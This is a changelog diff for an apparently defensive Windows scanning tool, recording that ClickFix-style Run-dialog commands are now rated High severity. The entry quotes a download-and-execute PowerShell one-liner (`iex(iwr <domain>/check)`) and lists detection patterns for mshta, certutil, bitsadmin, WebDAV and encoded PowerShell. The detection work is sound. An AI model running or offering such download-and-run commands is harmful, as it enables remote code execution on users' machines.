@@ -6,6 +6,8 @@ The format follows [Keep a Changelog](https://keepachangelog.com/); versions use
 
 ## [Unreleased]
 
+## [1.17.7] — 2026-12-15
+
 ### Fixed
 Found on one Windows machine in ordinary use that had been the target of ClickFix lures (docs/VALIDATION.md, "A machine with a ClickFix attempt").
 - **A command typed into Win+R that downloads and runs code is High (Windows).** `powershell iex(iwr <domain>/check -UseBasicParsing)` sat in RunMRU as an ordinary Review. `Test-RunDialogDownloadRun` now recognises the ClickFix shapes - `iex`/`Invoke-Expression` with a web cmdlet, `mshta` with a URL, a WebDAV `\\host@SSL\` path, `certutil -urlcache` / `bitsadmin /transfer`, encoded PowerShell - and the finding says the account should be treated as compromised until what it fetched is known. Other Run-dialog commands stay Review.
